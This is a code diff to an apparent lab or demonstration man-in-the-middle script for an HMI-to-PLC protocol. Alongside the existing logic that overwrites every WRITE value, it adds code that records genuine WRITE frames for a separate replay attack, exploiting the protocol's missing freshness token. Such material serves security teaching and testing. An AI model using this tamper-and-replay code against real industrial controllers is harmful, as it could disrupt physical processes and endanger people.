@@ -37,10 +37,26 @@ TARGET_HOST, TARGET_PORT = HOST, PORT + 1      # where the real PLC actually is
 
 TAMPER_VALUE = 100  # the attacker forces every written value to this
 
+CAPTURE_FILE = "captured_frame.bin"  # genuine WRITE frames are recorded here for replay_attack.py
+
+
+def capture(raw: bytes) -> None:
+    """Record a genuine HMI WRITE frame verbatim, so it can be replayed later.
+
+    This is passive sniffing: we save the real pre-tamper bytes (overwriting any
+    earlier capture) without needing to understand them. replay_attack.py reads
+    this file and re-sends it, and the PLC accepts it because the plaintext
+    protocol has no freshness token."""
+    with open(CAPTURE_FILE, "wb") as f:
+        f.write(raw)
+    print(f"  [MITM] captured WRITE frame -> {CAPTURE_FILE}")
+
 
 def tamper(raw: bytes) -> bytes:
     """Inspect one HMI->PLC frame; rewrite WRITE values, pass everything else through."""
     msg = decode_message(raw)
+    if msg.function_code == FunctionCode.WRITE:
+        capture(raw)  # sniff the genuine frame before any tampering
     if msg.function_code == FunctionCode.WRITE and msg.value != TAMPER_VALUE:
         print(f"  [MITM] WRITE reg {msg.register}: {msg.value} -> {TAMPER_VALUE} (tampered)")
         msg.value = TAMPER_VALUE
